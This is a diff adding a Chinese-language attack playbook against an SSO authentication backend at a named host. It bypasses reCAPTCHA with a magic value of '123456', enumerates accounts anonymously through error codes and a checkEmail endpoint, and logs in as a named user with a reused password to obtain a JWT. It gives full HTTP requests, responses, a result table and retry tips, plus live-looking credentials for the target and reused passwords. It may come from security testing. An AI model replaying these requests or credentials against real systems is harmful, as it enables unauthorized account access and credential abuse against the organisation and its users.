@@ -1,0 +1,68 @@
+# ad-auth/ad-system 认证后端：reCAPTCHA 魔法值 + 匿名枚举 + 弱凭据签发 JWT
+
+## 前置条件
+- 目标直连 443（curl -sk --noproxy '*'，无 --resolve）。
+- **正确前缀是 `/admin-api/**`，不是 `/api/**`**。`/api/**` 前缀返回原生 Spring 404 JSON —— 这正是此前该 host 被误判"无应用面"的原因，排查时优先换前缀重试。
+- 已知组织测试口令 `Test123456`（现网多个门户同口令复用）。
+
+## 漏洞点
+`test-officialauth.devadcs01.top:443` 在 `/admin-api/**` 前缀下暴露完整 ad-auth/ad-system 后端（SSO 认证服务）。
+
+### 1) reCAPTCHA 魔法值绕过
+登录接口对 reCAPTCHA 只做"非空"判断，接受固定值 `123456`：
+```http
+POST /admin-api/auth/v1/user/login HTTP/1.1
+Host: test-officialauth.devadcs01.top
+Content-Type: application/json
+
+{"loginEmail":"daliang@devadcs01.top","password":"Test123456","recaptchaToken":"123456"}
+```
+→ `HTTP/1.1 200`，`{"code":0,"msg":"操作成功","data":{"userId":"2110179449814290432","userName":"z1235412329","token":"eyJhbGciOiJIUzUxMiJ9..."}}`（HS512 JWT）
+
+阴性对照（证明 captcha 字段被服务端消费，123456 是有效魔法值而非忽略校验）：
+```http
+POST /admin-api/auth/v1/user/login HTTP/1.1
+Host: test-officialauth.devadcs01.top
+Content-Type: application/json
+
+{"loginEmail":"daliang@devadcs01.top","password":"Test123456"}
+```
+→ `{"code":1,"msg":"Google人机验证不能为空","data":null}`
+
+### 2) 匿名账号枚举 oracle
+登录接口错误码稳定区分：
+- `code:26` → "您输入的账号不存在，是否要注册账号？"（账号不存在）
+- `code:27` → "您输入的账号或密码错误..."（账号存在，口令错）
+
+另有无验证码、无 token 的 `checkEmail` 双通道：
+```http
+POST /admin-api/auth/v1/user/checkEmail HTTP/1.1
+Host: test-officialauth.devadcs01.top
+Content-Type: application/json
+
+{"loginEmail":"daliang@devadcs01.top"}
+```
+→ `200 (56B) {"code":0,"msg":"操作成功","data":{"isExists":true}}`
+
+### 3) 弱凭据登录签发 JWT
+`daliang@devadcs01.top / Test123456` + `recaptchaToken=123456` 直接签发 HS512 JWT。
+
+## 影响上限判定
+持 JWT 验证权限边界：
+- `GET /admin-api/system/menu/getPermissionInfo`（header: token）→ `code:0`，permissions 为门户级六项：`system:personal / system:money / system:pay:list / system:adSupermarket / system:pay:createOrder / system:manager`
+- `GET /admin-api/system/config/getConfigByKey?configKey=spring.datasource.url` → `{"code":1004,"msg":"没有权限"}`（未取得 system:config，数据库/Redis 连接串未泄露）
+
+## 判据速查
+| 现象 | 结论 |
+|------|------|
+| 带 recaptchaToken=123456 → code:0+token | 魔法值绕过生效 |
+| 删 recaptchaToken → code:1 | captcha 字段被消费（坐实绕过） |
+| code:26 | 账号不存在 |
+| code:27 | 账号存在+口令错（可定向爆破） |
+| checkEmail isExists | 匿名账号存在性 |
+| /admin-api 前缀返回 404 | 前缀错配，应换 /api/admin-api 或 /admin-api 重试 |
+
+## 常见失败原因
+1. 用了 `/api/**` 前缀 → 原生 Spring 404，误判"无应用面"；改用 `/admin-api/**`。
+2. 忘带 `recaptchaToken` 字段 → 返回 code:1。
+3. 走错 host：这是 SSO 认证服务（officialauth），与后台门户（officialadmin，前缀 `/api/admin-api/**`）不是同一 host，切勿混用前缀。
